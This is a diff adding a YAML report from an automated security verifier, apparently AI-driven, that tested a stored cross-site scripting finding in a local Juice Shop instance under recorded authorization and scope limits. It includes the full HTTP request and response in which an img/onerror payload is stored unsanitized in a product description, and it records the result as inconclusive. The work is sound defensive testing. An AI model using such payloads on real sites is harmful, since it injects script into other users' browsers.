@@ -1,0 +1,271 @@
+meta:
+  schema_version: 1
+  generated: '2026-12-21T06:09:19.582217Z'
+  verifier_version: 0.1.0a1 (f42f539d, 2026-12-21)
+  model: claude-sonnet-5
+  profile: claude
+  model_effort: low
+  model_calls: 15
+  source_assessment: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/results/juice-shop/standard/20261220-120639_dev_125e6e13/appsec-assessment-juice-shop-standard.yaml
+  source_assessment_sha256: d55b9b222ad13b4394a0ba3059572de08492f83cbabf93e169e95efcf4245fc9
+  target:
+    base_url: http://127.0.0.1:32768
+    environment: local
+    reachable: null
+    detected_build: null
+    build_match: unknown
+  scope:
+    file: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/.work/runs/juice-shop/standard/20261221-060854/verification/scope.yaml
+    sha256: c76b7688b83c371626743d7b06fb57513de4ab5b47464788bbaa2c28a672d02d
+    owner: appsec-analyzer-test suite
+    window_from: '2026-12-21T06:04:11Z'
+    window_until: '2026-12-21T18:09:11Z'
+  authorization:
+    confirmed: true
+    mode: ci-flag
+    at: '2026-12-21T06:09:13.683048Z'
+  limits:
+    max_requests: 2000
+    max_attempts: 12
+    max_calls: 500
+    max_duration_s: 900.0
+    rate_rps: 5
+    cost_limit_usd: 30.0
+  identities:
+  - role: account-1
+    authenticated: true
+  - role: account-2
+    authenticated: true
+  - role: admin-1
+    authenticated: true
+  summary:
+    confirmed: 0
+    shown_without_exploit: 0
+    not_reproducible: 0
+    blocked: 0
+    inconclusive: 1
+    not_attempted: 0
+    total: 1
+  safety:
+    mode: intrusive
+    read_only: false
+    access_restrictions_assumed: true
+    destructive_actions: forbidden
+    state_changes_cleaned: false
+  contacted_target: true
+  interrupted: false
+  earlier_hints: true
+  model_phases:
+    Test agent:
+      calls: 12
+      seconds: 73.034
+      usd: 0.3379328
+    Technical QA:
+      calls: 1
+      seconds: 8.504
+      usd: 0.051651999999999997
+  api_prices: true
+  show_costs: true
+results:
+- result_id: VF-001
+  finding_ref:
+    id: T-068
+    match_key: models/product.ts|CWE-79
+    instance: models/product.ts:61
+    title: Model setters skip sanitization when flag is enabled — models/product.ts:61
+    cwe: CWE-79
+    variant: null
+    variant_digest: null
+  class: xss
+  eligibility:
+    status: dynamic
+    reason: 'proof: browser-execution'
+  verdict: inconclusive
+  confidence: low
+  rationale: 'indicative, not proven: no indirect proof exists for this class; only
+    code evaluation has one, the name test (VER-066). Agent''s claim: The POST /api/Products
+    route (server.ts:399) was confirmed to accept an unsanitized description containing
+    the XSS marker payload: the response at step 8 echoed the raw, unescaped payload
+    ''<img src=x onerror="alert(...)">'' stored on the product (id 57), confirming
+    models/product.ts:61 skips sanitization. However, the browser_check tool refused
+    to navigate to the Angular search page (/#/search) because that route/path was
+    not recognized as part of this finding''s declared scope (''allowed: POST /api/Products''),
+    so I could not obtain a browser execution proof that the stored payload actually
+    ran in a victim''s browser. Per the XSS proof requirement, confirmed requires
+    a browser_check showing execution; that step could not be completed within the
+    remaining budget (1 decision left, browser_check refused).'
+  proof:
+    checked: false
+    contract: 3
+    missing:
+    - no indirect proof exists for this class; only code evaluation has one, the name
+      test (VER-066)
+    claimed: shown-without-exploit
+  identities_used:
+  - account-1
+  state_changes: []
+  deviation: null
+  observations:
+  - POST /api/Products with role account-1 stored description containing the marker
+    payload unsanitized (step 8), consistent with models/product.ts:61 skipping sanitizeSecure()
+    when restfulXssChallenge flag is active.
+  - browser_check to the search-result page that would render stored descriptions
+    as trusted HTML (frontend/src/app/search-result/search-result.component.ts) was
+    refused by the tool as out of declared route scope, preventing execution proof.
+  - 'Own test record: created with POST /api/Products, declared in server.ts, a request
+    outside this finding''s file (VER-008).'
+  - 'Derived request: POST /api/Products, supported by recorded step 6. Reason: server.ts:399
+    declares POST /api/Products allowed for isAuthorized users; used to create product
+    carrying marker in description to test unsanitized setter'
+  limits_hit: null
+  evidence:
+  - kind: har
+    path: evidence/T-068-poc.har
+    redacted: true
+    sha256: c3c29cbb90cdc90455872f63a9788d8be75900cd55e14a96e90f6d339546fbc0
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-068-model-setters-skip-sanitization-when-flag-is-enabled-http-1.png
+    sha256: 26e4f07bd758141e2977b794515decf2f1b1e6b88b72d6e5081c125ddd391e5d
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: test-agent
+    reviewable: true
+  poc:
+    file: evidence/T-068-poc.har
+    steps:
+    - step: 8
+      line: http_request POST http://127.0.0.1:32768/api/Products as account-1 → 201,
+        303 bytes
+      decisive: true
+    shown:
+    - step: 8
+      request: 'POST /api/Products HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 117
+
+        content-type: application/json
+
+
+        {"name":"vrf4858c9ac-test","description":"<img src=x onerror=\"alert(''vrf4858c9ac''.concat(''04ca0bd7''))\">","price":1}'
+      elapsed_ms: 28
+      response: 'HTTP/1.1 201 Created
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        location: /api/Products/57
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 303
+
+        etag: W/"12f-ud5z2hf1gwKXcgfGIHYWvSO5MmM"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 06:10:19 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"id":57,"name":"vrf4858c9ac-test","description":"<img
+        src=x onerror=\"alert(''vrf4858c9ac''.concat(''04ca0bd7''))\">","price":1,"updatedAt":"2026-12-21T06:10:19.585Z","createdAt":"2026-12-21T06:10:19.585Z","deluxePrice":null,"image":null,"alternateImages":null,"deletedAt":null}}'
+      role: attack
+      role_label: Create product with XSS payload in description field
+      request_excerpt: 'POST /api/Products HTTP/1.1
+
+
+        {"name":"vrf4858c9ac-test","description":"<img src=x onerror=\"alert(''vrf4858c9ac''.concat(''04ca0bd7''))\">","price":1}'
+      response_excerpt: 'HTTP/1.1 201 Created
+
+        location: /api/Products/57
+
+        content-type: application/json; charset=utf-8'
+      facts: []
+    presentation:
+      composed_by: test-agent
+      summary: The server accepted and stored a product description containing an
+        XSS payload without any sanitization, as shown by the unmodified payload returned
+        in the create response. This demonstrates the vulnerable, unsanitized setter
+        in models/product.ts, but no browser execution of the payload could be captured
+        because the rendering page was outside this finding's permitted request scope,
+        so this is sho…
+      left_out:
+      - the excerpt of step 8, which is not an exact quote from its recorded answer
+      - mark 1, which is not in the answer shown of step 8
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-068
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 8
+      status: observed
+      review: 1
+      summary: POST /api/Products with an authenticated, unprivileged identity stored
+        a raw unsanitized <img onerror> payload in the description field (HTTP 201,
+        echoed verbatim), confirming the evidenced code path (models/product.ts:61,
+        restfulXssChallenge branch) is reachable and skips sanitization at write time.
+    - step: 11
+      status: open
+      review: 1
+      summary: browser_check to the Angular search page that renders descriptions
+        via bypassSecurityTrustHtml was refused as out of the declared route scope
+        (only POST /api/Products authorized), so execution of the stored payload in
+        a victim browser could not be observed; this is a scope/capability limitation,
+        not a flaw in the test logic, and the resulting 'inconclusive' verdict is
+        appropriately limited to what was observed.
+  selection_reason: null
+  target_location:
+    source_file: models/product.ts
+    source_line: null
+  request_sources:
+  - verifier-derived
+  timing:
+    started: '2026-12-21T06:09:19.582638Z'
+    finished: '2026-12-21T06:11:07.037132Z'
+  readiness: uncertain
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
